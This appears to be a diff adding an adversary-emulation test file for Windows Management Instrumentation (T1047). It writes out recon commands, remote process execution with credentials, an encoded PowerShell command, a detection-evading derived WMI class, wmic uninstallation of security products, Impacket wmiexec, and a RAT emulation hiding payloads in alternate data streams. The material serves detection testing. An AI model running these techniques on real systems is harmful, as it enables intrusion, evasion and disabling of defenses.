@@ -1,0 +1,305 @@
+technique_id: T1047
+name: Windows Management Instrumentation
+platform: windows
+tests:
+- name: WMI Reconnaissance Users
+  description: "An adversary might use WMI to list all local User Accounts. \nWhen\
+    \ the test completes , there should be local user accounts information displayed\
+    \ on the command line."
+  command: 'wmic useraccount get /ALL /format:csv
+
+    '
+  cleanup: ''
+  input_arguments: {}
+- name: WMI Reconnaissance Processes
+  description: 'An adversary might use WMI to list Processes running on the compromised
+    host.
+
+    When the test completes , there should be running processes listed on the command
+    line.'
+  command: 'wmic process get caption,executablepath,commandline /format:csv
+
+    '
+  cleanup: ''
+  input_arguments: {}
+- name: WMI Reconnaissance Software
+  description: 'An adversary might use WMI to list installed Software hotfix and patches.
+
+    When the test completes, there should be a list of installed patches and when
+    they were installed.'
+  command: 'wmic qfe get description,installedOn /format:csv
+
+    '
+  cleanup: ''
+  input_arguments: {}
+- name: WMI Reconnaissance List Remote Services
+  description: "An adversary might use WMI to check if a certain Remote Service is\
+    \ running on a remote device. \nWhen the test completes, a service information\
+    \ will be displayed on the screen if it exists.\nA common feedback message is\
+    \ that \"No instance(s) Available\" if the service queried is not running.\nA\
+    \ common error message is \"Node - (provided IP or default)  ERROR Description\
+    \ =The RPC server is unavailable\" \nif the provided remote host is unreachable"
+  command: 'wmic /node:"#{node}" service where (caption like "%#{service_search_string}%")
+
+    '
+  cleanup: ''
+  input_arguments:
+    node:
+      description: Ip Address
+      type: string
+      default: 127.0.0.1
+    service_search_string:
+      description: Name Of Service
+      type: string
+      default: Spooler
+- name: WMI Execute Local Process
+  description: 'This test uses wmic.exe to execute a process on the local host.
+
+    When the test completes , a new process will be started locally .A notepad application
+    will be started when input is left on default.'
+  command: 'wmic process call create #{process_to_execute}
+
+    '
+  cleanup: 'wmic process where name=''#{process_to_execute}'' delete >nul 2>&1
+
+    '
+  input_arguments:
+    process_to_execute:
+      description: Name or path of process to execute.
+      type: string
+      default: notepad.exe
+- name: WMI Execute Remote Process
+  description: 'This test uses wmic.exe to execute a process on a remote host. Specify
+    a valid value for remote IP using the node parameter.
+
+    To clean up, provide the same node input as the one provided to run the test
+
+    A common error message is "Node - (provided IP or default)  ERROR Description
+    =The RPC server is unavailable" if the default or provided IP is unreachable'
+  command: 'wmic /user:#{user_name} /password:#{password} /node:"#{node}" process
+    call create #{process_to_execute}
+
+    '
+  cleanup: 'wmic /user:#{user_name} /password:#{password} /node:"#{node}" process
+    where name=''#{process_to_execute}'' delete >nul 2>&1
+
+    '
+  input_arguments:
+    node:
+      description: Ip Address
+      type: string
+      default: 127.0.0.1
+    user_name:
+      description: Username
+      type: string
+      default: DOMAIN\Administrator
+    password:
+      description: Password
+      type: string
+      default: P@ssw0rd1
+    process_to_execute:
+      description: Name or path of process to execute.
+      type: string
+      default: notepad.exe
+- name: Create a Process using WMI Query and an Encoded Command
+  description: "Solarigate persistence is achieved via backdoors deployed via various\
+    \ techniques including using PowerShell with an EncodedCommand\n Powershell -nop\
+    \ -exec bypass -EncodedCommand <encoded command>\nWhere the –EncodedCommand, once\
+    \ decoded, would resemble:\n  Invoke-WMIMethod win32_process -name create -argumentlist\
+    \ ‘rundll32 c:\\windows\\idmu\\common\\ypprop.dll _XInitImageFuncPtrs’ -ComputerName\
+    \ WORKSTATION\nThe EncodedCommand in this native is the following: Invoke-WmiMethod\
+    \ -Path win32_process -Name create -ArgumentList notepad.exe\nYou should expect\
+    \ to see notepad.exe running after execution of this test.\n[Solarigate Analysis\
+    \ from Microsoft](https://www.microsoft.com/security/blog/2020/12/18/analyzing-solorigate-the-compromised-dll-file-that-started-a-sophisticated-cyberattack-and-how-microsoft-defender-helps-protect/)"
+  command: 'powershell -exec bypass -e SQBuAHYAbwBrAGUALQBXAG0AaQBNAGUAdABoAG8AZAAgAC0AUABhAHQAaAAgAHcAaQBuADMAMgBfAHAAcgBvAGMAZQBzAHMAIAAtAE4AYQBtAGUAIABjAHIAZQBhAHQAZQAgAC0AQQByAGcAdQBtAGUAbgB0AEwAaQBzAHQAIABuAG8AdABlAHAAYQBkAC4AZQB4AGUA
+
+    '
+  cleanup: ''
+  input_arguments: {}
+- name: Create a Process using obfuscated Win32_Process
+  description: 'This test tries to mask process creation by creating a new class that
+    inherits from Win32_Process. Indirect call of suspicious method such as Win32_Process::Create
+    can break detection logic.
+
+    [Cybereason blog post No Win32_ProcessNeeded](https://www.cybereason.com/blog/wmi-lateral-movement-win32)'
+  command: '$Class = New-Object Management.ManagementClass(New-Object Management.ManagementPath("Win32_Process"))
+
+    $NewClass = $Class.Derive("#{new_class}")
+
+    $NewClass.Put()
+
+    Invoke-WmiMethod -Path #{new_class} -Name create -ArgumentList #{process_to_execute}
+
+    '
+  cleanup: '$CleanupClass = New-Object Management.ManagementClass(New-Object Management.ManagementPath("#{new_class}"))
+
+    try { $CleanupClass.Delete() } catch {}
+
+    '
+  input_arguments:
+    new_class:
+      description: Derived class name
+      type: string
+      default: Win32_Atomic
+    process_to_execute:
+      description: Name or path of process to execute.
+      type: string
+      default: notepad.exe
+- name: WMI Execute rundll32
+  description: This test uses wmic.exe to execute a DLL function using rundll32. Specify
+    a valid value for remote IP using the node parameter.
+  command: 'wmic /node:#{node} process call create "rundll32.exe \"#{dll_to_execute}\"
+    #{function_to_execute}"
+
+    '
+  cleanup: taskkill /f /im calculator.exe
+  input_arguments:
+    node:
+      description: Ip Address
+      type: string
+      default: 127.0.0.1
+    dll_to_execute:
+      description: Path to DLL.
+      type: string
+      default: PathToAtomicsFolder\..\ExternalPayloads\calc.dll
+    function_to_execute:
+      description: Name of DLL function to call
+      type: string
+      default: StartW
+- name: Application uninstall using WMIC
+  description: Emulates uninstalling  applications using WMIC.  This method only works
+    if the product was installed with an msi file.  APTs have been seen using this
+    to uninstall security products.
+  command: wmic /node:"#{node}" product where "name like '#{product}%%'" call uninstall
+  cleanup: msiexec /i "PathToAtomicsFolder\..\ExternalPayloads\tightvncinstaller.msi"
+    /qn /norestart
+  input_arguments:
+    node:
+      description: Computer the action is being executed against but defaults to the
+        localhost.
+      type: string
+      default: 127.0.0.1
+    product:
+      description: Enter the product name being uninstalled.  This will default to
+        TightVNC.
+      type: string
+      default: Tightvnc
+- name: Impacket wmiexec.py
+  description: wmiexec.py is tool included in the Impacket toolkit that allows to
+    execute commands remotely on a Windows System using WMI (Windows management Instrumentation).
+  command: 'cd #{uv_tool_bin_dir}
+
+    $optionalArgs = "#{optional_args}"
+
+    $argList = @("#{command}")
+
+    if (-not [string]::IsNullOrWhiteSpace($optionalArgs)) { $argList += $optionalArgs.Split("
+    ") }
+
+    .\wmiexec.py #{target_domain}/#{user_name}:#{password}@#{target_host} @argList
+
+    '
+  cleanup: "$env:PATH = \"#{uv_install_dir};#{uv_tool_bin_dir};$env:PATH\"\n$env:UV_TOOL_DIR\
+    \ = \"#{uv_tool_dir}\"\n$env:UV_TOOL_BIN_DIR = \"#{uv_tool_bin_dir}\"\nuv tool\
+    \ uninstall impacket 2>$null\nRemove-Item \"#{uv_tool_dir}\" -Recurse -Force -ErrorAction\
+    \ SilentlyContinue\nif (Test-Path \"$env:TEMP\\uv_installed_by_atomic\") {\n \
+    \ Remove-Item \"$env:TEMP\\uv_installed_by_atomic\" -Force -ErrorAction SilentlyContinue\n\
+    \  uv self uninstall 2>$null\n}\n"
+  input_arguments:
+    target_domain:
+      description: Domain of the Target machine.
+      type: string
+      default: $env:USERDNSDOMAIN
+    user_name:
+      description: username on the target machine.
+      type: string
+      default: $env:USERNAME
+    password:
+      description: password for the target machine
+      type: string
+      default: '1234'
+    target_host:
+      description: IP address or hostname of the target machine.
+      type: string
+      default: $env:COMPUTERNAME
+    command:
+      description: Command to execute on the target machine.
+      type: string
+      default: ipconfig
+    optional_args:
+      description: Additional arguments to use (like -k -no-pass)
+      type: string
+      default: null
+    uv_install_dir:
+      description: Directory where the uv binary is installed
+      type: path
+      default: $env:TEMP\uv
+    uv_tool_dir:
+      description: Directory where uv installs tool virtualenvs
+      type: path
+      default: $env:TEMP\uv\tools
+    uv_tool_bin_dir:
+      description: Directory where uv places tool executable shims
+      type: path
+      default: $env:TEMP\uv\tools\bin
+- name: AveMaria/Warzone program.bat WMIC Process Creation
+  description: 'Emulates the evasive behavior of the Ave Maria/Warzone RAT, which
+    follows these steps:
+
+    1. Creates a batch script (program_path) that runs commands found in its own ADS
+    named start (program_path:start)
+
+    2. Writes to program_path:start a wmiexec command that starts a process from an
+    ADS named ApplicationData of a specified file (ads_host:ApplicationData)
+
+    3. Writes to the ADS ads_host:ApplicationData the contents of an executable (normally
+    would be the ransomware)
+
+    4. Runs the batch script, which runs everything that was set up
+
+
+    Reference: https://www.splunk.com/en_us/blog/security/defending-the-gates-understanding-and-detecting-ave-maria-warzone-rat.html'
+  command: '$parent = Split-Path "#{program_path}"
+
+    New-Item -ItemType Directory -Path "$parent" -Force
+
+    New-Item -ItemType File -Path "#{program_path}" -Force
+
+    Set-Content -Path "#{program_path}" -Value "for /F `"usebackq tokens=*`" %%A in
+    (`"#{program_path}:start`") do %%A"
+
+    Set-Content -Path "#{program_path}" -Stream start -Value "wmic process call create
+    `"#{ads_host}:ApplicationData`""
+
+    Get-Content "#{payload_binary}" -Encoding Byte -Raw | Set-Content -Path "#{ads_host}"
+    -Stream ApplicationData -Encoding Byte
+
+    Start-Process "#{program_path}"
+
+    '
+  cleanup: 'Get-Process | Where-Object { $_.Path -eq "#{payload_binary}" } | Stop-Process
+    -Force -ErrorAction SilentlyContinue
+
+    Remove-Item "#{program_path}" -Force -ErrorAction Ignore
+
+    if (Test-Path -Path "$env:TEMP\ads_created"){Remove-Item -Path "#{ads_host}" -ErrorAction
+    Ignore} else {Remove-Item -Path "#{ads_host}" -Stream "ApplicationData" -ErrorAction
+    Ignore}
+
+    Remove-Item -Path "$env:TEMP\ads_created" -Force -ErrorAction Ignore
+
+    '
+  input_arguments:
+    payload_binary:
+      description: Benign executable to persist (stand-in for the malware payload)
+      type: path
+      default: C:\Windows\System32\calc.exe
+    program_path:
+      description: Full filepath (including filename) that the batch script is created
+        to
+      type: path
+      default: $env:TEMP\program.bat
+    ads_host:
+      description: File the Alternate Data Stream ApplicationData is attached to
+      type: path
+      default: $env:TEMP\ads
